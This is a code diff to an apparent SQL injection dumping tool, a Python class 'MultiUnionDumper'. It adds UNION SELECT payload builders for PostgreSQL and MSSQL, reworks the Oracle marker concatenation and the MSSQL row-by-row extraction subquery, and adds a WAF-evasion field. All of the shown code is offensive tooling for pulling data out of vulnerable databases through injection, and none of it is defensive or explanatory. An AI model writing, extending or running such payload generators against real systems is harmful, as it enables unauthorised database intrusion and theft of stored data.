@@ -485,6 +485,7 @@ class MultiUnionDumper:
             column_count=getattr(sqli_result, "column_count", 0),
             injectable_columns=getattr(sqli_result, "injectable_columns", None),
             prefix=getattr(sqli_result, "prefix", "'"),
+            waf_name=getattr(sqli_result, "waf_evasion", "") or "",
         )
 
     def get_stats_text(self) -> str:
@@ -647,9 +648,9 @@ class MultiUnionDumper:
         if profile.dbms == "oracle":
             # Oracle: NULL must be typed or use FROM DUAL
             nulls[profile.string_col] = (
-                f"CONCAT(CONCAT(CHR({self._str_to_chr(marker_start_str)}),"
-                f"{expression}),"
-                f"CHR({self._str_to_chr(marker_end_str)}))"
+                f"{self._str_to_chr(marker_start_str)}"
+                f"||({expression})"
+                f"||{self._str_to_chr(marker_end_str)}"
             )
             payload = (
                 f"{profile.prefix} UNION SELECT {','.join(nulls)} "
@@ -658,6 +659,22 @@ class MultiUnionDumper:
         elif profile.dbms == "sqlite":
             nulls[profile.string_col] = (
                 f"'{marker_start_str}'||({expression})||'{marker_end_str}'"
+            )
+            payload = f"{profile.prefix} UNION SELECT {','.join(nulls)}{profile.comment}"
+        elif profile.dbms == "postgresql":
+            # PostgreSQL: use CHR()||...|| concatenation (no 0x hex support)
+            chr_start = "||" .join(f"CHR({ord(c)})" for c in marker_start_str)
+            chr_end = "||" .join(f"CHR({ord(c)})" for c in marker_end_str)
+            nulls[profile.string_col] = (
+                f"{chr_start}||({expression})||{chr_end}"
+            )
+            payload = f"{profile.prefix} UNION SELECT {','.join(nulls)}{profile.comment}"
+        elif profile.dbms == "mssql":
+            # MSSQL: use CHAR()+...+ concatenation
+            char_start = "+" .join(f"CHAR({ord(c)})" for c in marker_start_str)
+            char_end = "+" .join(f"CHAR({ord(c)})" for c in marker_end_str)
+            nulls[profile.string_col] = (
+                f"{char_start}+CAST(({expression}) AS VARCHAR(MAX))+{char_end}"
             )
             payload = f"{profile.prefix} UNION SELECT {','.join(nulls)}{profile.comment}"
         else:
@@ -1079,8 +1096,8 @@ class MultiUnionDumper:
                     expr = f"(SELECT {col} FROM {from_clause} WHERE {where} LIMIT {row_offset},1)"
                 elif dbms == "mssql":
                     expr = (
-                        f"(SELECT {col} FROM {from_clause} WHERE {where} "
-                        f"ORDER BY 1 OFFSET {row_offset} ROWS FETCH NEXT 1 ROWS ONLY)"
+                        f"(SELECT {col} FROM (SELECT {col}, ROW_NUMBER() OVER(ORDER BY (SELECT NULL)) AS __rn "
+                        f"FROM {from_clause} WHERE {where}) AS __t WHERE __rn={row_offset+1})"
                     )
                 elif dbms == "postgresql":
                     expr = f"(SELECT {col} FROM {from_clause} WHERE {where} LIMIT 1 OFFSET {row_offset})"
